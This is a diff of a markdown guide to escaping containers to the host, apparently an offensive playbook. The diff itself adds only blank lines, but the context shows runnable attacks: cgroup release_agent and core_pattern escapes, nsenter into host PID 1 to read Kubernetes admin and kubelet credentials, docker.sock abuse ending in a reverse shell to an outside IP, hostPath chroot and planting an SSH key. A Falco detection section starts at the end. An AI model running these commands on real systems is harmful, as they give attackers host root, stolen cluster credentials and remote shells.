@@ -27,6 +27,7 @@ When the last task in a cgroup with `notify_on_release=1` exits, the host kernel
 `release_agent` **in the host init namespace as root**. With `CAP_SYS_ADMIN` + the `mount` syscall you
 can mount a fresh cgroup hierarchy, set `release_agent` to a script on a host-visible path, and trigger
 it. Full implementation in `scripts/release_agent_escape.sh`; core logic:
+
 ```bash
 set -e
 mkdir -p /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp 2>/dev/null || \
@@ -55,6 +56,7 @@ modern kernels mount cgroup RO inside containers, so prefer the explicit-CAP_SYS
 If `/proc/sys/kernel/core_pattern` is writable (privileged container, or via the runc-2025 procfs
 mount primitive), set a pipe handler. On the next crash *anywhere*, the kernel pipes the core to your
 program **as host root in the host namespace**:
+
 ```bash
 test -w /proc/sys/kernel/core_pattern && \
 printf '|/proc/%d/root/handler' "$(echo $$)" > /proc/sys/kernel/core_pattern   # %P-free pipe form
@@ -69,12 +71,14 @@ chmod +x /handler
 ulimit -c unlimited; sh -c 'kill -SIGSEGV $$'             # trigger
 cat /core_escape
 ```
+
 `scripts/release_agent_escape.sh -m core_pattern -c '<cmd>'` automates this variant.
 
 ## 3. `hostPID` + `nsenter` — join the host's namespaces
 
 With `hostPID: true` (or sharing the host PID ns) and `CAP_SYS_ADMIN`/root, host PID 1 is reachable and
 `nsenter` drops you straight into the host:
+
 ```bash
 ls -la /proc/1/exe          # if this is the host's /sbin/init (not the container entrypoint), hostPID=true
 nsenter --target 1 --mount --uts --ipc --net --pid -- bash   # full host shell
@@ -82,6 +86,7 @@ nsenter --target 1 --mount --uts --ipc --net --pid -- bash   # full host shell
 nsenter -t 1 -m -- cat /etc/kubernetes/admin.conf
 nsenter -t 1 -m -- cat /var/lib/kubelet/pki/kubelet-client-current.pem
 ```
+
 Even without hostPID, a privileged container can often see host processes via shared `/proc`; with
 `CAP_SYS_PTRACE` you can inject into host processes.
 
@@ -89,6 +94,7 @@ Even without hostPID, a privileged container can often see host processes via sh
 
 If `docker.sock`/`containerd.sock`/`crio.sock` is mounted, you control the runtime daemon (root on
 host) and can spawn a privileged container that mounts host `/`:
+
 ```bash
 # docker.sock: create+start a privileged container with host / bind-mounted, then chroot
 curl -s --unix-socket /var/run/docker.sock -X POST http://d/containers/create \
@@ -101,16 +107,19 @@ curl -s --unix-socket /var/run/docker.sock -X POST "http://d/containers/$cid/sta
 docker -H unix:///var/run/docker.sock run -v /:/host --privileged --rm alpine \
   chroot /host sh -c 'id; bash -i >& /dev/tcp/10.0.0.9/443 0>&1'
 ```
+
 For containerd/CRI-O use `crictl`/`ctr` against the socket: `ctr -a /run/containerd/containerd.sock
 images pull docker.io/library/alpine:latest && ctr run --privileged --mount type=bind,src=/,dst=/host,options=rbind:rw ...`.
 
 ## 5. `hostPath` `/` mount → write the host filesystem
 
 A pod with a `hostPath` of `/` (or `/etc`, `/root`, `/var/lib/kubelet`) gives direct host fs R/W:
+
 ```yaml
 volumes: [{ name: h, hostPath: { path: / } }]
 volumeMounts: [{ name: h, mountPath: /host }]
 ```
+
 ```bash
 chroot /host sh -c 'id'                                   # host root if uid0
 echo 'ssh-ed25519 AAAA... atk' >> /host/root/.ssh/authorized_keys
@@ -120,6 +129,7 @@ cp /host/var/lib/kubelet/pki/kubelet-client-current.pem /tmp     # node identity
 ## Detection
 
 **Falco — the canonical container-escape rule pack covers all five:**
+
 ```yaml
 - rule: Detect release_agent File Container Escapes
   condition: open_write and container and fd.name endswith "release_agent" and
